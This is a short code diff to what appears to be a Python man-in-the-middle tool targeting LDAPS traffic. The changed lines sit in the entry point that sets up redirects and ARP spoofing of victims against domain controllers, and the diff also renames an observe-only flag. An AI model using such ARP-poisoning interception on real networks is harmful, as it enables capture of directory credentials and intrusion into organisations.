@@ -1679,7 +1679,7 @@ class LdapConn(threading.Thread):
 # Entry point
 # --------------------------------------------------------------------------- #
 def run(args):
-    targets = exclude_targets(expand_targets(args.targets), args.exclude)
+    targets = exclude_targets(expand_targets(args.targets or ""), args.exclude)
     ports = [int(p) for p in args.ports.split(",")]
     log.info("[*] LDAPS mode  ports=%s  strip=%s  %d target(s)",
              ports, args.strip, len(targets))
@@ -1733,7 +1733,7 @@ def run(args):
     shutdown = Shutdown()
     spoofer = None
     enable_redirects(args, shutdown, ports, args.proxy_port, only_ips)
-    if not (args.no_arp or args.observe_only):
+    if not (args.no_arp or args.no_spoofing):
         # also poison the victims AGAINST the DCs (intra-/24 LDAP traffic = direct L2,
         # does not go through the gateway) - see the RDP mode.
         spoofer = ARPSpoofer(targets, args.gateway, args.interface,
